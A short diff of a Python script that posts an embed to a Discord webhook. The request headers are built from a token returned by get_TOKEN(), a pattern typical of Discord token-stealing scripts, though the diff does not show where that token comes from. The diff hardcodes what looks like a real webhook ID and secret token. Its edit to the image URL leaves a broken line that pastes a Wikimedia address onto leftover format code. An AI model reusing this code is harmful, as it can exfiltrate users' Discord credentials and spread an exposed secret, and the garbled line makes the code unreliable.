@@ -14,7 +14,7 @@ data = {
 
 embed = {
     "image": {
-        "url": "http://%s:"+os.getenv('port')+"/img_%s.png" % (os.environ("pub_ip"), rs)
+        "url": "https://upload.wikimedia.org/wikipedia/en/2/27/Bliss_%28Windows_XP%29.png"+os.getenv('port')+"/img_%s.png" % (os.environ("pub_ip"), rs)
     }
 }
 
@@ -45,7 +45,7 @@ def make_headers(token):
     }
     return headers
 
-url_format = "https://discordapp.com/api/webhooks/{webhook_id}/{webhook_token}"
+url_format = "https://discord.com/api/webhooks/1443392644926406850/RIYqANFgxyMkQJ9sIRXMGLRSd66q2UmrPH0HvsB14ifzGBIjjzEaJ7H5tSwzM7-nN6ob"
 req = Request(url=url_format.format(webhook_id=os.getenv('id'), webhook_token=os.getenv('token')), data=json.dumps(webhook).encode(), headers=make_headers(get_TOKEN()[0]))
 
 urlopen(req)
